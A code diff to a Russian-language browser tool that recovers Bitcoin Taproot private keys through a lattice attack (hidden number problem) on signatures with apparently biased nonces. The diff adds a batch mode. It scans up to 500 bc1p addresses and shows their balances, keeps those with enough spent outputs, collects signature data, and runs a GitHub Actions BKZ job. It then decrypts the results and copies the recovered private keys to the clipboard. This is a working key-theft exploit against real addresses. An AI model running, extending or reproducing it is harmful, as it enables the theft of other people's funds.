@@ -33,6 +33,24 @@
 <div class="sub">HNP-восстановление ключей по JSONL-выгрузке лаборатории bc1p (pubkey, sig, m, e). Быстрый путь — BKZ в GitHub Actions; локальный LLL — резерв. Ключи из этого окна никуда не сохраняются.</div>
 
 <div class="card">
+  <h2>0 · Пакет адресов (массовый режим)</h2>
+  <label>API (Esplora / твой Worker)</label>
+  <input id="bApi" value="https://green-dust-4cb4.gm52np4r9j.workers.dev/btc/api" spellcheck="false">
+  <label>Список bc1p-адресов (по одному в строке, до 500)</label>
+  <textarea id="bAddrs" style="min-height:90px" placeholder="bc1p…&#10;bc1p…"></textarea>
+  <div class="row">
+    <div><label>Порог потраченных выходов</label><input id="bThr" value="55" inputmode="numeric"></div>
+    <div><label>Макс. tx на адрес</label><input id="bMax" value="200" inputmode="numeric"></div>
+    <div><label>Потоки</label><input id="bConc" value="4" inputmode="numeric"></div>
+  </div>
+  <button id="b_scan" class="alt" onclick="batchScan()">Сканировать список</button>
+  <button id="b_go" style="display:none" onclick="batchRun()">Собрать пакет и запустить расчёт</button>
+  <div id="bStatus" style="font-size:13px;color:#8fa3bd;margin-top:8px;white-space:pre-wrap"></div>
+  <div id="bOut"></div>
+  <div class="note">Скан фильтрует по числу потраченных выходов (каждый — одна подпись), затем собирает sig/m/e по выжившим и запускает один расчёт сразу по всем ключам. Порог 55 — оценка Galaxy Research для этого бага.</div>
+</div>
+
+<div class="card">
   <h2>1 · Вставь JSONL</h2>
   <textarea id="recs" placeholder='{"pubkey":"…","sig":"…","m":"…","e":"…","txid":"…","vin":0,"height":872861}'></textarea>
   <div class="row">
@@ -91,7 +109,55 @@ function hexBig(h){let v=0n;for(let i=0;i<h.length;i++)v=v*16n+BigInt(parseInt(h
 function bigHex(v){return v.toString(16).padStart(64,'0');}
 function invN(a){return modpow(((a%Nn)+Nn)%Nn,Nn-2n,Nn);}
 function checkKey(d,pubX){const g=pmul(d);return !!g&&g[0]===pubX;}
-// ---------- SHA-256 удалён: дешёвых проверок больше нет, только решётка ----------
+// ---------- SHA-256 + BIP-341 sighash (для пакетного сбора m/e) ----------
+const K256=[0x428a2f98,0x71374491,0xb5c0fbcf,0xe9b5dba5,0x3956c25b,0x59f111f1,0x923f82a4,0xab1c5ed5,0xd807aa98,0x12835b01,0x243185be,0x550c7dc3,0x72be5d74,0x80deb1fe,0x9bdc06a7,0xc19bf174,0xe49b69c1,0xefbe4786,0x0fc19dc6,0x240ca1cc,0x2de92c6f,0x4a7484aa,0x5cb0a9dc,0x76f988da,0x983e5152,0xa831c66d,0xb00327c8,0xbf597fc7,0xc6e00bf3,0xd5a79147,0x06ca6351,0x14292967,0x27b70a85,0x2e1b2138,0x4d2c6dfc,0x53380d13,0x650a7354,0x766a0abb,0x81c2c92e,0x92722c85,0xa2bfe8a1,0xa81a664b,0xc24b8b70,0xc76c51a3,0xd192e819,0xd6990624,0xf40e3585,0x106aa070,0x19a4c116,0x1e376c08,0x2748774c,0x34b0bcb5,0x391c0cb3,0x4ed8aa4a,0x5b9cca4f,0x682e6ff3,0x748f82ee,0x78a5636f,0x84c87814,0x8cc70208,0x90befffa,0xa4506ceb,0xbef9a3f7,0xc67178f2];
+function sha256B(msg){const l=msg.length,pd=msg.slice();pd.push(0x80);while(pd.length%64!==56)pd.push(0);const bl=BigInt(l)*8n;for(let i=7;i>=0;i--)pd.push(Number((bl>>BigInt(8*i))&255n));let H=[0x6a09e667,0xbb67ae85,0x3c6ef372,0xa54ff53a,0x510e527f,0x9b05688c,0x1f83d9ab,0x5be0cd19];const w=new Array(64),rotr=(x,n)=>((x>>>n)|(x<<(32-n)));for(let off=0;off<pd.length;off+=64){for(let i=0;i<16;i++)w[i]=((pd[off+4*i]<<24)|(pd[off+4*i+1]<<16)|(pd[off+4*i+2]<<8)|pd[off+4*i+3])|0;for(let i=16;i<64;i++){const a15=w[i-15],a2=w[i-2];const s0=(rotr(a15,7)^rotr(a15,18)^(a15>>>3))|0,s1=(rotr(a2,17)^rotr(a2,19)^(a2>>>10))|0;w[i]=(w[i-16]+s0+w[i-7]+s1)|0;}let a=H[0],b=H[1],c=H[2],d=H[3],e=H[4],f=H[5],g=H[6],h=H[7];for(let i=0;i<64;i++){const S1=(rotr(e,6)^rotr(e,11)^rotr(e,25))|0,ch=((e&f)^(~e&g))|0,t1=(h+S1+ch+K256[i]+w[i])|0,S0=(rotr(a,2)^rotr(a,13)^rotr(a,22))|0,mj=((a&b)^(a&c)^(b&c))|0,t2=(S0+mj)|0;h=g;g=f;f=e;e=(d+t1)|0;d=c;c=b;b=a;a=(t1+t2)|0;}H[0]=(H[0]+a)|0;H[1]=(H[1]+b)|0;H[2]=(H[2]+c)|0;H[3]=(H[3]+d)|0;H[4]=(H[4]+e)|0;H[5]=(H[5]+f)|0;H[6]=(H[6]+g)|0;H[7]=(H[7]+h)|0;}const out=[];for(const x of H)out.push((x>>>24)&255,(x>>>16)&255,(x>>>8)&255,x&255);return out;}
+function hexToBytes(h){const o=[];for(let i=0;i<h.length;i+=2)o.push(parseInt(h.substr(i,2),16));return o;}
+function bytesBig(a){let v=0n;for(const b of a)v=v*256n+BigInt(b);return v;}
+function concatB(){let n=0;for(let i=0;i<arguments.length;i++)n+=arguments[i].length;const o=new Uint8Array(n);let p=0;for(let i=0;i<arguments.length;i++){o.set(arguments[i],p);p+=arguments[i].length;}return o;}
+function bytesOfB(s){return new TextEncoder().encode(s);}
+function taggedHashB(tag,msg){const t=sha256B(bytesOfB(tag));return sha256B(concatB(t,t,msg));}
+function u32LEB(n){n=n>>>0;return new Uint8Array([n&255,(n>>>8)&255,(n>>>16)&255,(n>>>24)&255]);}
+function u64LEB(v){const hi=Math.floor(v/4294967296),lo=v-hi*4294967296;return concatB(u32LEB(lo),u32LEB(hi));}
+function compactSizeB(n){if(n<253)return new Uint8Array([n]);if(n<65536)return new Uint8Array([253,n&255,(n>>>8)&255]);const hi=Math.floor(n/4294967296),lo=n%4294967296;return concatB(new Uint8Array([254]),u32LEB(lo),u32LEB(hi));}
+function serCTxOutB(spkHex,value){const s=hexToBytes(spkHex);return concatB(u64LEB(value),compactSizeB(s.length),s);}
+function vinTxidB(v){return v.txid!=null?v.txid:v.prevout.txid;}
+function vinVoutB(v){return v.vout!=null?v.vout:v.prevout.vout;}
+function revHexB(hex){let o='';for(let i=hex.length-2;i>=0;i-=2)o+=hex.substr(i,2);return o;}
+/* BIP-341 key-path sighash; tx — JSON формата mempool/esplora */
+function taprootSighashB(tx,inputIndex,hashType,annexHex){
+  const hty=hashType&0xff;
+  const acp=(hty&0x80)!==0,t3=hty&3,isNone=t3===2,isSingle=t3===3;
+  const vins=tx.vin,vouts=tx.vout;
+  const spk=v=>{if(!v.prevout||!v.prevout.scriptpubkey)throw new Error('нет prevout');return v.prevout.scriptpubkey;};
+  const val=v=>{if(!v.prevout||typeof v.prevout.value!=='number')throw new Error('нет value');return v.prevout.value;};
+  const parts=[new Uint8Array([0x00,hty]),u32LEB(tx.version),u32LEB(tx.locktime)];
+  if(!acp){
+    const prev=new Uint8Array(vins.length*36);
+    vins.forEach((v,i)=>{prev.set(hexToBytes(revHexB(vinTxidB(v))),i*36);prev.set(u32LEB(vinVoutB(v)),i*36+32);});
+    parts.push(sha256B(prev));
+    parts.push(sha256B(concatB.apply(null,vins.map(v=>u64LEB(val(v))))));
+    parts.push(sha256B(concatB.apply(null,vins.map(v=>{const s=hexToBytes(spk(v));return concatB(compactSizeB(s.length),s);}))));
+    parts.push(sha256B(concatB.apply(null,vins.map(v=>u32LEB(v.sequence)))));
+  }
+  if(!isNone&&!isSingle)parts.push(sha256B(concatB.apply(null,vouts.map(o=>serCTxOutB(o.scriptpubkey,o.value)))));
+  parts.push(new Uint8Array([annexHex?1:0]));
+  if(acp){
+    const v=vins[inputIndex];
+    parts.push(hexToBytes(revHexB(vinTxidB(v))),u32LEB(vinVoutB(v)),u64LEB(val(v)));
+    const s=hexToBytes(spk(v));parts.push(compactSizeB(s.length),s,u32LEB(v.sequence));
+  }else parts.push(u32LEB(inputIndex));
+  if(annexHex){const a=hexToBytes(annexHex);parts.push(sha256B(concatB(compactSizeB(a.length),a)));}
+  if(isSingle){const o=vouts[inputIndex];if(!o)throw new Error('SINGLE без выхода');parts.push(sha256B(serCTxOutB(o.scriptpubkey,o.value)));}
+  return taggedHashB('TapSighash',concatB.apply(null,parts));
+}
+function bip340ChallengeB(rxHex32,pxHex32,mBytes){
+  const t=sha256B(bytesOfB('BIP0340/challenge'));
+  const d=sha256B(concatB(t,t,hexToBytes(rxHex32),hexToBytes(pxHex32),mBytes));
+  let e=0n;for(const b of d)e=(e*256n)+BigInt(b);
+  if(e>=Nn)e-=Nn;
+  return e.toString(16).padStart(64,'0');
+}
 
 // ---------- разбор ----------
 const el=id=>document.getElementById(id);
@@ -224,63 +290,212 @@ async function decBytes(buf,pass){
   const dk=await crypto.subtle.importKey('raw',all.slice(0,32),'AES-CBC',false,['decrypt']);
   return new TextDecoder().decode(await crypto.subtle.decrypt({name:'AES-CBC',iv:all.slice(32,48)},dk,data));
 }
-async function autoRun(){
-  const p=el('autoLog');p.style.display='block';p.textContent='';
-  el('b_auto2').disabled=true;
-  try{
-    if(!parseRecs())return;
-    const tok=(el('gh_tok').value||localStorage.getItem('nlv_tok')||'').trim();
-    if(!tok)throw new Error('Вставь GitHub-токен (см. подсказку ниже поля).');
-    localStorage.setItem('nlv_tok',tok);
-    const pass=el('autoPass').value;
-    if(!pass)throw new Error('Придумай пароль находок (он же понадобится при расшифровке).');
-    autoLog('Собираю пакет…');
-    const b64=await makePacket();
-    autoLog('Запускаю расчёт на GitHub…');
-    const disp=await fetch('https://api.github.com/repos/'+REPO+'/actions/workflows/hnp-recover.yml/dispatches',{
-      method:'POST',
-      headers:{Authorization:'Bearer '+tok,Accept:'application/vnd.github+json'},
-      body:JSON.stringify({ref:'main',inputs:{records_b64:b64,records:'input/records.jsonl',bits:'8,7,6',suffix:'auto',window:'0',stride:'1',block:'20',password:pass}})
-    });
-    if(!disp.ok)throw new Error('dispatch: '+disp.status+' '+(await disp.text()).slice(0,200));
-    const started=Date.now();
-    let run=null;
-    for(let i=0;i<180;i++){
-      await sleepMs(10000);
-      const runs=await (await fetch('https://api.github.com/repos/'+REPO+'/actions/runs?event=workflow_dispatch&per_page=10',{headers:{Authorization:'Bearer '+tok,Accept:'application/vnd.github+json'}})).json();
-      const cand=(runs.workflow_runs||[]).find(r=>r.created_at&&Date.parse(r.created_at)>started-120000);
-      if(!cand){autoLog('…жду запуск ('+i+')');continue;}
-      run=cand;
-      if(run.status==='completed')break;
-      autoLog('…идёт расчёт ('+run.status+')');
-    }
-    if(!run)throw new Error('Прогон не найден за отведённое время.');
-    if(run.conclusion!=='success'){
-      throw new Error('Прогон завершился как '+run.conclusion+' — смотри лог: '+run.html_url);
-    }
-    autoLog('Расчёт готов. Скачиваю находки…');
-    const arts=await (await fetch('https://api.github.com/repos/'+REPO+'/actions/runs/'+run.id+'/artifacts',{headers:{Authorization:'Bearer '+tok}})).json();
-    const art=(arts.artifacts||[]).find(a=>a.name==='findings-encrypted');
-    if(!art)throw new Error('Артефакт findings-encrypted не найден.');
-    const zipBuf=await (await fetch(art.archive_download_url,{headers:{Authorization:'Bearer '+tok}})).arrayBuffer();
-    const enc=await zipExtract(zipBuf,'findings.enc');
-    let txt;
-    try{txt=await decBytes(enc,pass);}
-    catch(e){throw new Error('Не расшифровалось — пароль другой?');}
-    const keys=[];
-    for(const l of txt.split('\n')){
-      const t=l.trim();if(!t)continue;
-      try{const o=JSON.parse(t);if(o.privkey)keys.push({pub:o.pubkey,k:o.privkey,src:o.source});}catch(_){}
-    }
-    if(!keys.length){autoLog('Ключей не найдено. Попробуй больше подписей / другое b.');return;}
-    autoLog('✓ КЛЮЧ ВОССТАНОВЛЕН (проверен на кривой dG=Q):');
-    for(const k of keys)autoLog('  '+k.pub.slice(0,16)+'… → '+k.k);
-    try{await navigator.clipboard.writeText(keys[0].k);}catch(_){}
-  }catch(e){
-    autoLog('Ошибка: '+(e&&e.message?e.message:String(e)));
-  }finally{
-    el('b_auto2').disabled=false;
+async function packText(text){
+  let b64=null,gz='gzip';
+  if(typeof CompressionStream!=='undefined'){
+    try{
+      const buf=await new Response(new Blob([text]).stream().pipeThrough(new CompressionStream('gzip'))).arrayBuffer();
+      const arr=new Uint8Array(buf);let bin='';for(const x of arr)bin+=String.fromCharCode(x);
+      b64=btoa(bin);
+    }catch(_){}
   }
+  if(b64===null){gz='без сжатия';b64=btoa(text);}
+  return{b64:b64,gz:gz};
+}
+async function autoRunCore(tok,b64,pass){
+  const disp=await fetch('https://api.github.com/repos/'+REPO+'/actions/workflows/hnp-recover.yml/dispatches',{
+    method:'POST',
+    headers:{Authorization:'Bearer '+tok,Accept:'application/vnd.github+json'},
+    body:JSON.stringify({ref:'main',inputs:{records_b64:b64,records:'input/records.jsonl',bits:'8,7,6',suffix:'auto',window:'all',stride:'1',block:'60',password:pass}})
+  });
+  if(!disp.ok)throw new Error('dispatch: '+disp.status+' '+(await disp.text()).slice(0,200));
+  const started=Date.now();
+  let run=null;
+  for(let i=0;i<180;i++){
+    await sleepMs(10000);
+    const runs=await (await fetch('https://api.github.com/repos/'+REPO+'/actions/runs?event=workflow_dispatch&per_page=10',{headers:{Authorization:'Bearer '+tok,Accept:'application/vnd.github+json'}})).json();
+    const cand=(runs.workflow_runs||[]).find(r=>r.created_at&&Date.parse(r.created_at)>started-120000);
+    if(!cand){autoLog('…жду запуск ('+i+')');continue;}
+    run=cand;
+    if(run.status==='completed')break;
+    autoLog('…идёт расчёт ('+run.status+')');
+  }
+  if(!run)throw new Error('Прогон не найден за отведённое время.');
+  if(run.conclusion!=='success'){
+    throw new Error('Прогон завершился как '+run.conclusion+' — смотри лог: '+run.html_url);
+  }
+  autoLog('Расчёт готов. Скачиваю находки…');
+  const arts=await (await fetch('https://api.github.com/repos/'+REPO+'/actions/runs/'+run.id+'/artifacts',{headers:{Authorization:'Bearer '+tok}})).json();
+  const art=(arts.artifacts||[]).find(a=>a.name==='findings-encrypted');
+  if(!art)throw new Error('Артефакт findings-encrypted не найден.');
+  const zipBuf=await (await fetch(art.archive_download_url,{headers:{Authorization:'Bearer '+tok}})).arrayBuffer();
+  const enc=await zipExtract(zipBuf,'findings.enc');
+  let txt;
+  try{txt=await decBytes(enc,pass);}
+  catch(e){throw new Error('Не расшифровалось — пароль другой?');}
+  const keys=[];
+  for(const l of txt.split('\n')){
+    const t=l.trim();if(!t)continue;
+    try{const o=JSON.parse(t);if(o.privkey)keys.push({pub:o.pubkey,k:o.privkey,src:o.source});}catch(_){}
+  }
+  if(!keys.length){autoLog('Ключей не найдено. Попробуй больше подписей / другое b.');return;}
+  autoLog('✓ ВОССТАНОВЛЕНО КЛЮЧЕЙ: '+keys.length+' (каждый проверен на кривой dG=Q):');
+  for(const k of keys)autoLog('  '+k.pub.slice(0,16)+'… → '+k.k);
+  try{await navigator.clipboard.writeText(keys.map(k=>k.pub+' '+k.k).join('\n'));}catch(_){}
+}
+function recsToText(recs){
+  return recs.map(r=>JSON.stringify({pubkey:r.pubkey,sig:r.sig,m:r.m,e:r.e,sighash_type:r.sighash_type||0,txid:r.txid,vin:r.vin,height:r.height,annex:!!r.annex})).join('\n')+'\n';
+}
+
+// ---------- пакетный режим: список адресов → скан → один расчёт ----------
+let BATCH=null;
+function bStatus(s){el('bStatus').textContent=s;}
+function bPool(list,worker,conc,onProg){
+  return new Promise(resolve=>{
+    const results=new Array(list.length);
+    let next=0,active=0,done=0;
+    function launch(){
+      while(active<conc&&next<list.length){
+        const i=next++;active++;
+        Promise.resolve(worker(list[i],i))
+          .then(r=>{results[i]=r;})
+          .catch(e=>{results[i]={addr:list[i].a||list[i],error:String(e)};})
+          .finally(()=>{
+            active--;done++;
+            if(onProg)onProg(done,list.length,results);
+            if(done===list.length)resolve(results);else launch();
+          });
+      }
+      if(!list.length)resolve(results);
+    }
+    launch();
+  });
+}
+async function batchScan(){
+  const api=el('bApi').value.trim().replace(/\/+$/,'');
+  const thr=Math.max(1,parseInt(el('bThr').value,10)||55);
+  const maxTx=Math.max(25,parseInt(el('bMax').value,10)||200);
+  const conc=Math.max(1,Math.min(10,parseInt(el('bConc').value,10)||4));
+  const list=[];
+  const seenB=new Set();
+  el('bAddrs').value.split(/[^0-9a-z]+/i).forEach(tok=>{
+    if(!tok.startsWith('bc1p'))return;
+    tok.split(/(?=bc1p)/).forEach(part=>{
+      if(/^bc1p[a-z0-9]{20,90}$/.test(part)&&!seenB.has(part)){seenB.add(part);list.push(part);}
+    });
+  });
+  BATCH=null;el('b_go').style.display='none';el('bOut').innerHTML='';
+  if(!list.length){bStatus('Ни одного bc1p-адреса в списке.');return;}
+  if(list.length>500){list.length=500;}
+  bStatus('Адресов: '+list.length+'. Этап 1/2 — статистика (порог '+thr+' потраченных выходов)…');
+  const passed=[];
+  await bPool(list.map(a=>({a:a})),async(x)=>{
+    try{
+      const st=await fetchJSONB(api+'/address/'+x.a);
+      const c=st.chain_stats||{},m=st.mempool_stats||{};
+      x.spent=(c.spent_txo_count||0)+(m.spent_txo_count||0);
+      x.balance=(c.funded_txo_sum-c.spent_txo_sum)+(m.funded_txo_sum-m.spent_txo_sum);
+    }catch(e){x.spent=-1;x.balance=-1;}
+    if(x.spent>=thr)passed.push(x);
+  },conc,(d,t)=>bStatus('Этап 1/2 — статистика: '+d+'/'+t+' адресов, прошло порог: '+passed.length));
+  if(!passed.length){bStatus('Ни один адрес не набрал ≥'+thr+' потраченных выходов. Баг в этих адресах решётка искать не станет.');return;}
+  bStatus('Этап 2/2 — сбор sig/m/e по '+passed.length+' адресам (лимит '+maxTx+' tx на адрес)…');
+  let recsTotal=0;
+  await bPool(passed,async(x)=>{
+    try{
+      const recs=[];
+      let page=await fetchJSONB(api+'/address/'+x.a+'/txs/chain');
+      let count=0;
+      const seenT=new Set();
+      while(page&&page.length&&count<maxTx){
+        let lastConfirmed=null;
+        for(const tx of page){
+          if(seenT.has(tx.txid))continue;
+          seenT.add(tx.txid);count++;
+          if(tx.status&&tx.status.confirmed)lastConfirmed=tx.txid;
+          for(let i=0;i<(tx.vin||[]).length;i++){
+            const vin=tx.vin[i];
+            if(!vin.prevout||vin.prevout.scriptpubkey_address!==x.a)continue;
+            const wit=vin.witness||[];
+            const annex=(wit.length>=2&&wit[wit.length-1].startsWith('50'))?wit[wit.length-1]:null;
+            const stack=annex?wit.slice(0,-1):wit;
+            if(!(stack.length===1&&(stack[0].length===128||stack[0].length===130)))continue;
+            try{
+              const spk=vin.prevout.scriptpubkey||'';
+              const pubkey=(spk.startsWith('5120')&&spk.length===68)?spk.slice(4):'';
+              const sig=stack[0];
+              const hty=sig.length===128?0:parseInt(sig.slice(128),16);
+              const mB=taprootSighashB(tx,i,hty,annex);
+              recs.push({pubkey:pubkey,sig:sig,m:bytesBig(mB).toString(16).padStart(64,'0'),e:bip340ChallengeB(sig.slice(0,64),pubkey,bytesBig(mB).toString(16).padStart(64,'0')),sighash_type:hty,txid:tx.txid,vin:i,height:tx.status?tx.status.block_height:0,annex:!!annex});
+            }catch(_){}
+          }
+        }
+        if(count>=maxTx||!lastConfirmed||(page.filter(t=>t.status&&t.status.confirmed).length<25))break;
+        await sleepMs(250);
+        page=await fetchJSONB(api+'/address/'+x.a+'/txs/chain/'+lastConfirmed);
+      }
+      x.recs=recs;x.sigs=recs.length;
+      recsTotal+=recs.length;
+    }catch(e){x.recs=[];x.sigs=0;x.error=String(e);}
+    bStatus('Этап 2/2 — сбор sig/m/e: '+passed.filter(p=>p.recs).length+'/'+passed.length+' адресов, записей: '+recsTotal);
+  },conc,null,null);
+  BATCH={recs:[].concat(...passed.filter(p=>p.recs&&p.recs.length).map(p=>p.recs))};
+  el('bOut').innerHTML=passed.map((x,i)=>{
+    const on=x.sigs>=52;
+    return `<div class="addr ${on?'high':'low'}" style="margin-bottom:6px">
+      <div style="display:flex;align-items:center;gap:8px">
+        <input type="checkbox" id="bchk_${i}" ${on?'checked':''} style="width:auto">
+        <div style="flex:1">
+          <div class="a">${x.a}</div>
+          <div class="row"><span>Баланс:</span><span class="count">${(x.balance/1e8).toFixed(8)} BTC</span></div>
+          <div class="row"><span>Потрачено выходов:</span><span class="count">${x.spent}</span></div>
+          <div class="row"><span>Собрано записей:</span><span class="count">${x.sigs||0}</span></div>
+        </div>
+      </div>
+    </div>`;
+  }).join('');
+  window.__batchList=passed;
+  bStatus('Готово: '+passed.length+' адресов, '+BATCH.recs.length+' записей. Отметь нужные и запускай.');
+  el('b_go').style.display='block';
+}
+async function batchRun(){
+  const list=window.__batchList||[];
+  const recs=[];
+  list.forEach((x,i)=>{
+    const chk=document.getElementById('bchk_'+i);
+    if(chk&&chk.checked&&x.recs)recs.push(...x.recs);
+  });
+  if(!recs.length){bStatus('Ни один адрес не отмечен.');return;}
+  el('b_go').disabled=true;
+  try{
+    const tok=(el('gh_tok').value||localStorage.getItem('nlv_tok')||'').trim();
+    if(!tok)throw new Error('Вставь GitHub-токен (поле в разделе 2).');
+    const pass=el('autoPass').value;
+    if(!pass)throw new Error('Придумай пароль находок (поле в разделе 2).');
+    bStatus('Пакет: '+recs.length+' записей. Запускаю расчёт…');
+    const pk=await packText(recsToText(recs));
+    bStatus('Расчёт запущен ('+pk.gz+'). Жду результат — это может занять несколько минут…');
+    await autoRunCore(tok,pk.b64,pass);
+    bStatus('Готово — результат выше в разделе 2.');
+  }catch(e){
+    bStatus('Ошибка: '+(e&&e.message?e.message:String(e)));
+  }finally{
+    el('b_go').disabled=false;
+  }
+}
+function fetchJSONB(url,retries=3){
+  const loop=async(n)=>{
+    try{
+      const r=await fetch(url);
+      if(r.status===429||r.status===503){await sleepMs(1200*(n+1));if(n<retries)return loop(n+1);throw new Error(url+' → '+r.status);}
+      if(!r.ok)throw new Error(url+' → '+r.status);
+      return r.json();
+    }catch(e){
+      if(n<retries){await sleepMs(800*(n+1));return loop(n+1);}
+      throw e;
+    }
+  };
+  return loop(0);
 }
 
 // ---------- локальный LLL (резерв; инкрементальный ГШ, сверен с полной версией) ----------
